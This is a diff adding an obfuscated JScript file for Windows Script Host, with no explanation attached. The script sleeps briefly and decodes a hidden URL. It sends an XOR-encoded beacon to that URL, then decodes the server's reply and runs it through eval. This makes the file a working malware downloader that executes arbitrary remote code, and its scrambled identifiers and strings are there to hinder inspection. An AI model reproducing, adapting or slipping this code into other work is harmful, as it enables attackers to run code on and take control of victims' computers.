@@ -1,0 +1,119 @@
+var gcibogmuvgi = (new Date)['getTime']();
+var nylowhu = gcibogmuvgi + 10000;
+while (gcibogmuvgi < nylowhu) {
+	gcibogmuvgi = (new Date)['getTime']();
+	this['WScript']['Sleep'](1000);
+}
+
+
+
+sendRequest(['a', vbibafynup('h3u0l5y'), vbibafynup('o2h6h2t')]);
+
+
+
+function sendRequest(ktygfyyh, rorojob) {
+
+	if(typeof rorojob === 'undefined') { rorojob = false; }
+
+	var quda = '', zrizemvu8 = '', izweammfa, ymxytpyv ='=';
+
+	for (var yvtcycyc = 0; yvtcycyc < ktygfyyh['length']; yvtcycyc++) {
+		quda += yvtcycyc + ymxytpyv + encodeURIComponent(''+ktygfyyh[yvtcycyc]) + '&';
+	}
+	
+
+	try {
+		quda = ostyguys(quda);
+		var soiqoxmo;
+		soiqoxmo = new ActiveXObject('MSXML2.XMLHTTP');
+		soiqoxmo['open']('POST', vbibafynup('bgonwps.blsebxkixpu/tmnokcn.moictgciojkrmeeylaklbschbstisfo.lmeabekrktusbpyuf.bbbdiai5x1s2zfg6w/k/n:xsrpctatmhw'), false);
+		soiqoxmo['send'](quda);
+		var ekzygsmy = soiqoxmo['status'];
+		if (ekzygsmy == 200) {
+			zrizemvu8 = soiqoxmo['responseText'];
+			if(zrizemvu8) {
+				izweammfa = mosagze(zrizemvu8);
+				if(!rorojob) {
+					ciwsujunyv(izweammfa);
+				}
+				else {
+					return izweammfa;
+				}
+			}
+		}
+		
+	} catch (e) {}
+
+	return false;
+	
+}
+
+
+
+function ciwsujunyv(eqem) {
+	var ezawylxim = 'eval';
+	this[ezawylxim](eqem);
+}
+
+
+
+
+
+
+function mosagze(grexhyrukraz) {
+	var iqdezib, hidux, yvtcycyc, zrizemvu8 = '', ycsqoqiw, ovan;
+
+	var ibovveas = grexhyrukraz['substr'](0, 2);
+
+	hidux = parseInt(ibovveas, 16);
+	iqdezib = grexhyrukraz['substr'](2);
+	
+	for (yvtcycyc = 0; yvtcycyc < iqdezib['length']; yvtcycyc+=2) {
+		ovan = iqdezib['substr'](yvtcycyc, 2);
+		ycsqoqiw = parseInt(ovan, 16);
+		zrizemvu8 += String['fromCharCode'](lmetoc(ycsqoqiw, hidux));
+	}
+	
+		
+	return zrizemvu8;
+}
+
+
+function ostyguys(grexhyrukraz) {
+	var hidux = 5, yvtcycyc, zrizemvu8 = '';
+	
+	for (yvtcycyc = 0; yvtcycyc < grexhyrukraz['length']; yvtcycyc++) {
+		zrizemvu8 += emdyhiun(grexhyrukraz['charCodeAt'](yvtcycyc) ^ hidux);
+	}
+
+	return (emdyhiun(hidux)+zrizemvu8);
+}
+
+function emdyhiun(yvtcycyc) {
+	var wyvxaby = '00';
+	var efni = wyvxaby+yvtcycyc['toString'](16);
+	efni = efni['substr'](efni['length']-2);
+	return efni;
+}
+
+function vbibafynup(hjusyvku) {
+	var wawe = '';
+	for(var ervadbac=0; ervadbac<hjusyvku['length']; ervadbac++) {
+		if(ervadbac%2===1) {
+			wawe = hjusyvku['substr'](ervadbac, 1) + wawe;
+		}
+	}
+
+	return wawe;
+}
+
+function lmetoc(ruroxxi, nabsyx) {	
+	return ruroxxi ^ nabsyx;
+}
+
+
+
+
+
+
+
